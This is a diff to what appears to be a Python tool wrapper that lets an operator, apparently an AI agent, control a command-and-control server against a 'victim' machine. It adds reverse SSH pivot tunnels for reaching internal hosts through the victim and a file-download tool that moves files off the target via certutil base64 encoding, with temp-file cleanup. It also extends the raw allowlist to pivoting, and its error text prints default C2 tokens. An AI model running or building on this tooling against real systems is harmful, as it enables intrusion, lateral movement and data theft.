@@ -104,7 +104,7 @@ def connect(host: str, port: int, token: str,
         s.close()
         raise ConnectionError(
             f"Authentication failed — the server at {host}:{port} rejected the "
-            f"token you presented ({token!r}); it replied: {resp.get('message')!r}. "
+            f"token you presented (<masked>); it replied: {resp.get('message')!r}. "
             "Lab mock default token: 'labtoken' (pass --token labtoken). "
             "Target C2 server: its C2_AUTH_TOKEN (default 'changeme'). "
             f"Process currently owning port {port}: {_listener_info(port)}")
@@ -131,6 +131,8 @@ def _send(module: str, payload: dict) -> dict:
 # ──────────────────────────────────────────────────────────────────────
 
 class ShellChannel:
+    _MAX_BUF = 10_485_760  # 10 MB total buffer cap
+
     def __init__(self, sock: socket.socket, peer: tuple):
         self.sock = sock
         self.peer = peer
@@ -148,6 +150,8 @@ class ShellChannel:
                     break
                 with self._lock:
                     self.buf.append(data)
+                    while sum(len(b) for b in self.buf) > self._MAX_BUF and self.buf:
+                        self.buf.pop(0)
             except OSError:
                 break
         self._alive = False
@@ -330,6 +334,32 @@ def t_ssh_disconnect(session_id: str):
     return _send("ssh", {"action": "disconnect", "session_id": session_id})
 
 
+# ── Pivot (reverse SSH tunnels through the victim) ────────────────
+
+@tool("pivot_open", "Open a reverse SSH tunnel through the victim to reach an internal host. CHANGES TARGET STATE.",
+      {"host": "string, internal target host", "port": "int, internal target port",
+       "username": "string, SSH user for the tunnel", "password": "string (optional)",
+       "session_id": "string (optional)"},
+      destructive=True)
+def t_pivot_open(host: str, port: int, username: str, password: str = "",
+                 session_id: str | None = None):
+    p: dict[str, Any] = {"action": "open", "host": host, "port": port,
+                         "username": username, "password": password,
+                         "session_id": session_id or f"{host}:{port}"}
+    return _send("pivot", p)
+
+
+@tool("pivot_stop", "Stop a reverse SSH tunnel.", {"session_id": "string"},
+      destructive=True)
+def t_pivot_stop(session_id: str):
+    return _send("pivot", {"action": "stop", "session_id": session_id})
+
+
+@tool("pivot_list", "List active reverse SSH tunnels through the victim.", {})
+def t_pivot_list():
+    return _send("pivot", {"action": "list"})
+
+
 # ── RDP ──────────────────────────────────────────────────────────────
 
 @tool("rdp_probe", "Check whether an RDP port is open on a host.",
@@ -504,7 +534,8 @@ def t_dir_list(path: str):
       destructive=True, needs="shell")
 def t_file_send(local_path: str, remote_path: str, chunk_chars: int = 700):
     try:
-        data = open(local_path, "rb").read()
+        with open(local_path, "rb") as fh:
+            data = fh.read()
     except OSError as exc:
         return {"status": "error", "message": f"Cannot read local file — {exc}"}
     b64 = base64.b64encode(data).decode()
@@ -524,9 +555,38 @@ def t_file_send(local_path: str, remote_path: str, chunk_chars: int = 700):
             "output": r.get("output", "")}
 
 
+@tool("file_download", "Download a file from the target to the operator machine via "
+      "the shell channel (base64 + certutil encode).",
+      {"remote_path": "string, path on the target",
+       "local_path": "string, path on the operator machine"},
+      needs="shell")
+def t_file_download(remote_path: str, local_path: str):
+    import base64 as b64mod
+    tmp = f"{remote_path}.b64.tmp"
+    r = t_shell_exec(f'certutil -encode "{remote_path}" "{tmp}"', settle_s=2.0, max_s=20)
+    if "error" in r.get("output", "").lower() and r.get("status") != "ok":
+        return {"status": "error", "message": f"certutil encode failed: {r.get('output', '')}"}
+    r2 = t_shell_exec(f'type "{tmp}"', settle_s=2.0, max_s=15)
+    t_shell_exec(f'del /q "{tmp}" 2>nul', settle_s=0.8, max_s=5)
+    raw = r2.get("output", "")
+    # Strip certutil headers/footers and the command echo
+    lines = [l.strip() for l in raw.splitlines()
+             if l.strip() and not l.strip().startswith("-----")
+             and not l.strip().startswith("CertUtil")
+             and ">" not in l and "type " not in l.lower()]
+    try:
+        decoded = b64mod.b64decode("".join(lines))
+        with open(local_path, "wb") as fh:
+            fh.write(decoded)
+        return {"status": "ok", "remote_path": remote_path, "local_path": local_path,
+                "bytes": len(decoded)}
+    except Exception as exc:
+        return {"status": "error", "message": f"decode/write failed: {exc}"}
+
+
 # ── Raw (allowlisted) ────────────────────────────────────────────────
 
-RAW_ALLOWED = {"ssh", "rdp", "registry", "activity", "notify", "shell"}
+RAW_ALLOWED = {"ssh", "rdp", "registry", "activity", "notify", "shell", "pivot"}
 
 
 @tool("raw", "Send any module/action payload verbatim (allowlisted modules only).",
